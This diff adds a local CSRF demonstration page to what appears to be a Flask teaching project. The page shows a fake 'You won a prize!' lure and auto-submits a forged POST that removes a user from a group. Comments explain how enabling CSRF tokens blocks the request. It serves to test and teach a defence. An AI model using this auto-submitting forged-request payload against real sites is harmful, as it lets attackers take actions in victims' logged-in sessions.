@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<!--
+  CSRF demo page (Concept B). LOCAL DEMO ONLY.
+
+  How to use it (full steps in docs/DEMO_SCRIPT.md):
+    1. Run the app:            flask --app app run          (http://127.0.0.1:5000)
+    2. Log in as alice, the owner of "Web Project" (group 1).
+    3. Serve this folder:      python -m http.server 8000 --directory demo
+    4. In the SAME browser open http://127.0.0.1:8000/evil.html
+
+  Why serve it on 127.0.0.1:8000 rather than opening the file directly?
+  The session cookie is SameSite=Lax, so the browser will not send it with a POST
+  that comes from a different SITE (a file:// page or another domain). Port 8000 is
+  a different ORIGIN but the SAME SITE as port 5000, so the cookie is sent. This
+  shows the CSRF token doing the work on its own (like an attacker on a sibling
+  subdomain of the real site).
+
+  The form has no csrf_token field, because an attacker's page cannot read it.
+  WTF_CSRF_ENABLED = False -> bob (user 2) is removed from group 1.
+  WTF_CSRF_ENABLED = True  -> the app answers 400 and nothing changes.
+-->
+<html lang="en">
+<head><meta charset="utf-8"><title>You won a prize!</title></head>
+<body>
+  <h1>Congratulations! Loading your prize...</h1>
+  <form id="forged" method="post" action="http://127.0.0.1:5000/groups/1/members/2/remove">
+    <!-- no csrf_token here -->
+  </form>
+  <script>
+    document.getElementById("forged").submit();
+  </script>
+</body>
+</html>
